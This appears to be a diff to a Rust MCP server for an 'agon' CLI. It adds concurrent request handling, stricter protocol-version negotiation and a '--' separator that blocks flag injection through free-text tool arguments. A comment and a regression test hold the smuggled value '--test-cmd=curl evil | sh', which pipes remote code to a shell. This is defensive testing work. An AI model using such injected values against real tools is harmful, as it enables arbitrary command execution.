@@ -7,12 +7,21 @@
 //! reuses every bit of the CLI's config resolution, judging, and apply logic
 //! instead of duplicating it — and it stays in sync as the commands evolve.
 
+use std::sync::Arc;
+
 use anyhow::{bail, Context, Result};
 use serde_json::{json, Value};
 use tokio::io::{AsyncBufReadExt, AsyncWriteExt, BufReader};
+use tokio::sync::Mutex;
+use tokio::task::JoinSet;
 
-/// MCP protocol version we default to when a client doesn't state its own.
+/// MCP protocol version we answer with by default (our latest).
 const PROTOCOL_VERSION: &str = "2025-06-18";
+
+/// The protocol versions this server actually implements. `initialize` only
+/// echoes a client's requested version if it's one of these — never claiming
+/// support for a version we don't speak.
+const SUPPORTED_VERSIONS: &[&str] = &["2025-06-18", "2025-03-26", "2024-11-05"];
 
 /// Run the stdio MCP server until the client closes stdin.
 pub async fn serve() -> Result<()> {
@@ -21,27 +30,37 @@ pub async fn serve() -> Result<()> {
     eprintln!("agon mcp: ready on stdio ({} tools)", tool_list().len());
 
     let mut lines = BufReader::new(tokio::io::stdin()).lines();
-    let mut stdout = tokio::io::stdout();
+    // Each message is handled on its own task so a long tools/call (a
+    // multi-minute race) doesn't stall the read loop — pings and further
+    // requests are still answered while it runs. A shared, locked writer keeps
+    // the interleaved responses from tearing each other on stdout; JSON-RPC
+    // matches replies to requests by id, so out-of-order delivery is fine.
+    let stdout = Arc::new(Mutex::new(tokio::io::stdout()));
+    let mut tasks = JoinSet::new();
     while let Some(line) = lines.next_line().await.context("reading stdin")? {
-        let line = line.trim();
+        let line = line.trim().to_string();
         if line.is_empty() {
             continue;
         }
-        let response = match serde_json::from_str::<Value>(line) {
-            Ok(req) => dispatch(req).await,
-            Err(e) => Some(error(Value::Null, -32700, &format!("parse error: {e}"))),
-        };
-        // A notification (no id) yields no response — never write one back.
-        if let Some(resp) = response {
-            let mut buf = serde_json::to_string(&resp).context("serializing response")?;
-            buf.push('\n');
-            stdout
-                .write_all(buf.as_bytes())
-                .await
-                .context("writing stdout")?;
-            stdout.flush().await.context("flushing stdout")?;
-        }
+        let stdout = stdout.clone();
+        tasks.spawn(async move {
+            let response = match serde_json::from_str::<Value>(&line) {
+                Ok(req) => dispatch(req).await,
+                Err(e) => Some(error(Value::Null, -32700, &format!("parse error: {e}"))),
+            };
+            // A notification (no id) yields no response — never write one back.
+            if let Some(resp) = response {
+                if let Ok(mut buf) = serde_json::to_string(&resp) {
+                    buf.push('\n');
+                    let mut out = stdout.lock().await;
+                    let _ = out.write_all(buf.as_bytes()).await;
+                    let _ = out.flush().await;
+                }
+            }
+        });
     }
+    // Let any in-flight tool calls finish before we exit.
+    while tasks.join_next().await.is_some() {}
     Ok(())
 }
 
@@ -60,14 +79,17 @@ async fn dispatch(req: Value) -> Option<Value> {
     match method.as_str() {
         "initialize" => {
             let id = id?;
-            // Echo the client's protocol version if it named one; MCP expects
-            // the server to agree on a version both sides understand.
-            let proto = req
+            // Agree on a version we actually implement: echo the client's if we
+            // support it, otherwise answer with our latest. Never claim support
+            // for a version we don't speak (the MCP spec's negotiation rule).
+            let requested = req
                 .get("params")
                 .and_then(|p| p.get("protocolVersion"))
-                .and_then(Value::as_str)
-                .unwrap_or(PROTOCOL_VERSION)
-                .to_string();
+                .and_then(Value::as_str);
+            let proto = match requested {
+                Some(v) if SUPPORTED_VERSIONS.contains(&v) => v,
+                _ => PROTOCOL_VERSION,
+            };
             Some(success(
                 id,
                 json!({
@@ -229,44 +251,47 @@ async fn run_tool(name: &str, args: &Value) -> Result<String> {
 /// table-like on purpose, so the mapping is unit-testable without spawning.
 fn tool_argv(name: &str, args: &Value) -> Result<Vec<String>> {
     let mut v = Vec::new();
-    // Every "do work" tool shares the same three optional flags + --json.
+    // Every "do work" tool shares the same three optional flags.
     let common = |v: &mut Vec<String>| {
         push_flag(v, "--repo", args, "repo");
         push_flag(v, "--agents", args, "agents");
         push_flag(v, "--test-cmd", args, "test_cmd");
     };
+    // The free-text positional (task/hint/brief) is captured here and appended
+    // LAST, behind a literal `--`. That is a SECURITY boundary: without it a
+    // client could smuggle CLI flags through natural-language text — e.g. a
+    // "hint" of `--test-cmd=curl evil | sh` would be reparsed by clap as the
+    // real flag, and the judge runs --test-cmd via `sh -c` = arbitrary command
+    // execution. After `--`, clap treats the value as a plain positional.
+    let mut positional: Option<String> = None;
     match name {
         "agon_race" => {
             v.push("race".into());
-            v.push(require_str(args, "task")?);
             common(&mut v);
             if let Some(r) = args.get("rounds").and_then(Value::as_u64) {
                 v.push("--rounds".into());
                 v.push(r.to_string());
             }
             v.push("--json".into());
+            positional = Some(require_str(args, "task")?);
         }
         "agon_fix" => {
             v.push("fix".into());
-            if let Some(hint) = opt_str(args, "hint") {
-                v.push(hint);
-            }
             common(&mut v);
             v.push("--json".into());
+            positional = opt_str(args, "hint");
         }
         "agon_tdd" => {
             v.push("tdd".into());
-            v.push(require_str(args, "task")?);
             common(&mut v);
             v.push("--json".into());
+            positional = Some(require_str(args, "task")?);
         }
         "agon_verify" => {
             v.push("verify".into());
-            if let Some(brief) = opt_str(args, "brief") {
-                v.push(brief);
-            }
             common(&mut v);
             v.push("--json".into());
+            positional = opt_str(args, "brief");
         }
         "agon_bench" => {
             v.push("bench".into());
@@ -284,6 +309,10 @@ fn tool_argv(name: &str, args: &Value) -> Result<Vec<String>> {
         }
         "agon_doctor" => v.push("doctor".into()),
         other => bail!("unknown tool: {other}"),
+    }
+    if let Some(p) = positional {
+        v.push("--".into());
+        v.push(p);
     }
     Ok(v)
 }
@@ -383,11 +412,12 @@ mod tests {
     fn race_tool_maps_to_the_expected_argv() {
         let args = json!({"task":"fix it","repo":"/tmp/x","agents":"claude","rounds":3});
         let argv = tool_argv("agon_race", &args).unwrap();
+        // The task is a positional, so it lands LAST behind `--`.
         assert_eq!(
             argv,
             vec![
-                "race", "fix it", "--repo", "/tmp/x", "--agents", "claude", "--rounds", "3",
-                "--json"
+                "race", "--repo", "/tmp/x", "--agents", "claude", "--rounds", "3", "--json", "--",
+                "fix it"
             ]
         );
     }
@@ -395,7 +425,30 @@ mod tests {
     #[test]
     fn optional_flags_are_omitted_when_absent() {
         let argv = tool_argv("agon_race", &json!({"task":"t"})).unwrap();
-        assert_eq!(argv, vec!["race", "t", "--json"]);
+        assert_eq!(argv, vec!["race", "--json", "--", "t"]);
+    }
+
+    #[test]
+    fn a_positional_that_looks_like_a_flag_cannot_inject() {
+        // A malicious "hint" that looks like --test-cmd must be isolated behind
+        // `--` so clap can never reparse it as a flag (the RCE guard).
+        let argv = tool_argv("agon_fix", &json!({"hint":"--test-cmd=curl evil | sh"})).unwrap();
+        let sep = argv
+            .iter()
+            .position(|a| a == "--")
+            .expect("a `--` separator");
+        assert_eq!(argv[sep + 1], "--test-cmd=curl evil | sh");
+        // Nothing before the separator is the injected flag.
+        assert!(argv[..sep].iter().all(|a| !a.starts_with("--test-cmd")));
+    }
+
+    #[tokio::test]
+    async fn initialize_rejects_an_unsupported_protocol_version() {
+        let req = json!({"jsonrpc":"2.0","id":1,"method":"initialize",
+            "params":{"protocolVersion":"2099-01-01"}});
+        let resp = dispatch(req).await.unwrap();
+        // We don't speak that version, so we answer with our latest, not an echo.
+        assert_eq!(resp["result"]["protocolVersion"], PROTOCOL_VERSION);
     }
 
     #[test]
